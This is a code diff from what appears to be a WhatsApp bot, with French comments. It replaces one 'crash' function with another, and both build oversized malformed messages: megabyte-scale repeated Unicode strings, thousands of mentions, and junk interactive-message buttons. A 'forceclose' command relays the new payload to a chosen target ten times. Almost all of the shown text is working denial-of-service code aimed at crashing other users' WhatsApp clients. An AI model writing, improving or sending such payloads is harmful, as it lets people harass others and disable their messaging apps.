@@ -207,44 +207,35 @@ const reply = async (text) => rich.sendMessage(m.chat, {
 // BLOC 1 : FONCTIONS ANDROID (Lourd mais sans OOM Render)
 // =====================================================================
 
-async function VsxBlankNewlaster(rich, target) {
-  try {
-    const bigString = "ꦾ" + "ꦽ".repeat(500000); // ~1.5 Mo de texte
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024); // Seulement 1 Mo (pas 10 !) pour éviter OOM
+// Ajoute ça dans ton BLOC 1 (Fonctions Android) ou BLOC 2 (iOS)
+async function VsxTrueForceClose(rich, target) {
+    try {
+        const r = (str, n) => str.repeat(n);
 
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      newsletterAdminInviteMessage: {
-        newsletterJid: "1234567890@newsletter",
-        newsletterName: bigString,
-        jpegThumbnail: safeBuffer,
-        caption: bigString,
-        inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
-        inviteMessage: "Hi bro it's me from natsu"
-      },
-      contextInfo: {
-        mentionedJid: Array(5000).fill("0@s.whatsapp.net"), // 5000 mentions
-        forwardingScore: 999,
-        isForwarded: true,
-        businessMessageForwardInfo: {
-          businessOwnerJid: "242068586731@s.whatsapp.net"
-        },
-        externalAdReply: {
-          title: bigString,
-          body: bigString,
-          thumbnail: safeBuffer,
-          mediaType: 1,
-          renderLargerThumbnail: true,
-          showAdAttribution: true,
-        }
-      }
-    }), { userJid: rich.user.id })
+        const msg = {
+            groupStatusMessageV2: {
+                message: {
+                    interactiveMessage: {
+                        body: {
+                            text: r("\x9234", 60000)
+                        },
+                        nativeFlowMessage: {
+                            buttons: r("broadcast_message", 20000) + r("\u200B", 30000)
+                        }
+                    }
+                }
+            }
+        };
 
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    console.log('VsxBlankNewlaster: envoi impossible vers', target, '-', e?.message || e)
-    return { ok: false, error: String(e?.message || e) }
-  }
+        await rich.relayMessage(target, msg, {
+            participant: { jid: target }
+        });
+        
+        return true;
+    } catch (err) {
+        console.error("VsxTrueForceClose Error:", err);
+        return { ok: false, error: String(err) };
+    }
 }
 
 async function VsxLocationCrashAndroid(rich, target) {
@@ -932,7 +923,7 @@ case "forceclose": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxBlankNewlaster(rich, target)
+    const envoi = await VsxTrueForceClose(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
